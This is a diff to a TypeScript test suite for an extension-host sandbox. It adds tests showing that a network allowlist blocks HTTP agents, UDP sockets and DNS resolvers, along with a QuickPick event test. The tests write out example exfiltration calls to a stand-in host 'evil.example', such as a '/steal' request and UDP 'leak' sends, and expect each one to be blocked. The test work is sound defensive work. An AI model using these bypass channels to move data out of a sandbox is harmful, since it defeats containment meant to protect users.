@@ -1,6 +1,9 @@
 import childProcess from "node:child_process";
+import dgram from "node:dgram";
+import dns from "node:dns";
 import fs from "node:fs";
 import http from "node:http";
+import https from "node:https";
 import Module from "node:module";
 import os from "node:os";
 import path from "node:path";
@@ -46,6 +49,8 @@ function makeHostAndExt(caps: string[]) {
     if (m.m && m.id === undefined) notifications.push({ m: m.m, p: m.p });
     if (m.m === "auth/getSession" && typeof m.id === "number") {
       rpc.receive({ t: "res", id: m.id, r: { id: "gh-1", accessToken: "gho_test_token", account: { id: "octocat", label: "Octocat" }, scopes: ["repo"] } });
+    } else if (m.m === "auth/checkGrant" && typeof m.id === "number") {
+      rpc.receive({ t: "res", id: m.id, r: false });
     } else if (typeof m.id === "number") {
       rpc.receive({ t: "res", id: m.id, r: true });
     }
@@ -449,5 +454,85 @@ describe("Phase 5: VS Code Extension Host Parity & Node-Level Capability Sandbox
     clearHostApis(hc);
     const api2 = buildApi(hc, ext);
     expect(api2).not.toBe(api1);
+  });
+
+  it("P1-7: closes extNetworkAllowlist bypasses on http.ClientRequest, http(s).Agent/globalAgent, dgram, and dns(.promises).Resolver", async () => {
+    const { hc, ext } = makeHostAndExt(["network"]);
+    hc.networkAllowlist = new Map([[ext.id.toLowerCase(), ["api.allowed.example", "*.trusted.example"]]]);
+
+    const sHttp = wrapNodeModuleForExtension(hc, ext, "node:http", http);
+    const sHttps = wrapNodeModuleForExtension(hc, ext, "node:https", https);
+    const sDgram = wrapNodeModuleForExtension(hc, ext, "node:dgram", dgram);
+    const sDns = wrapNodeModuleForExtension(hc, ext, "node:dns", dns);
+    const sDnsPromises = wrapNodeModuleForExtension(hc, ext, "node:dns/promises", dns.promises);
+
+    // 1. http.ClientRequest constructor must enforce allowlist
+    expect(() => new sHttp.ClientRequest("http://evil.example/steal")).toThrow(/extNetworkAllowlist/);
+    expect(() => new sHttp.ClientRequest({ host: "evil.example", port: 80 })).toThrow(/extNetworkAllowlist/);
+
+    // 2. http.Agent / https.Agent / globalAgent createConnection must enforce allowlist
+    const httpAgent = new sHttp.Agent();
+    expect(() => httpAgent.createConnection({ host: "evil.example", port: 80 })).toThrow(/extNetworkAllowlist/);
+    expect(() => sHttp.globalAgent.createConnection({ host: "evil.example", port: 80 })).toThrow(/extNetworkAllowlist/);
+    const httpsAgent = new sHttps.Agent();
+    expect(() => httpsAgent.createConnection({ host: "evil.example", port: 443 })).toThrow(/extNetworkAllowlist/);
+    expect(() => httpsAgent.createConnection({ host: "api.allowed.example", servername: "evil.example", port: 443 })).toThrow(/extNetworkAllowlist/);
+    expect(() => sHttps.globalAgent.createConnection({ host: "evil.example", port: 443 })).toThrow(/extNetworkAllowlist/);
+    httpAgent.destroy();
+    httpsAgent.destroy();
+
+    // 3. dgram.createSocket send() and connect() must enforce allowlist
+    const udp = sDgram.createSocket("udp4");
+    try {
+      expect(() => udp.send("leak", 53, "evil.example")).toThrow(/extNetworkAllowlist/);
+      expect(() => udp.send(Buffer.from("leak"), 0, 4, 53, "evil.example")).toThrow(/extNetworkAllowlist/);
+      expect(() => udp.send("leak", 53)).toThrow(/extNetworkAllowlist/);
+      expect(() => udp.connect(53, "evil.example")).toThrow(/extNetworkAllowlist/);
+    } finally {
+      udp.close();
+    }
+
+    // 4. dns.Resolver & dns/promises.Resolver resolve* methods must enforce allowlist
+    const resolver = new sDns.Resolver();
+    expect(() => resolver.resolve4("evil.example", () => {})).toThrow(/extNetworkAllowlist/);
+    expect(() => resolver.resolveTxt("evil.example", () => {})).toThrow(/extNetworkAllowlist/);
+    expect(() => resolver.reverse("1.2.3.4", () => {})).toThrow(/extNetworkAllowlist/);
+
+    const pResolver = new sDnsPromises.Resolver();
+    await expect(pResolver.resolve4("evil.example")).rejects.toThrow(/extNetworkAllowlist/);
+    await expect(pResolver.resolve6("evil.example")).rejects.toThrow(/extNetworkAllowlist/);
+
+    const viaNested = new sDns.promises.Resolver();
+    await expect(viaNested.resolveTxt("evil.example")).rejects.toThrow(/extNetworkAllowlist/);
+  });
+
+  it("P2-10: QuickPick accept does not emit duplicate onDidChangeSelection when indices are unchanged", () => {
+    const { hc, ext } = makeHostAndExt([]);
+    hc.quickPickSessions = new Map();
+    const vscode = buildApi(hc, ext) as Record<string, any>; // eslint-disable-line @typescript-eslint/no-explicit-any
+
+    const qp = vscode.window.createQuickPick();
+    qp.items = [{ label: "Alpha" }, { label: "Beta" }, { label: "Gamma" }];
+    const selCalls: string[][] = [];
+    let acceptCount = 0;
+    qp.onDidChangeSelection((items: { label: string }[]) => selCalls.push(items.map((x) => x.label)));
+    qp.onDidAccept(() => {
+      acceptCount++;
+    });
+
+    const controller = [...hc.quickPickSessions.values()][0];
+    expect(controller).toBeDefined();
+
+    // Select index 1, then accept with the same index [1] -> onDidChangeSelection fires ONCE
+    controller.handleEvent({ type: "selection", indices: [1] });
+    controller.handleEvent({ type: "accept", indices: [1] });
+    expect(selCalls).toEqual([["Beta"]]);
+    expect(acceptCount).toBe(1);
+
+    // Accept directly with a DIFFERENT index [2] -> onDidChangeSelection fires for the change
+    controller.handleEvent({ type: "accept", indices: [2] });
+    expect(selCalls).toEqual([["Beta"], ["Gamma"]]);
+    expect(acceptCount).toBe(2);
+    qp.dispose();
   });
 });
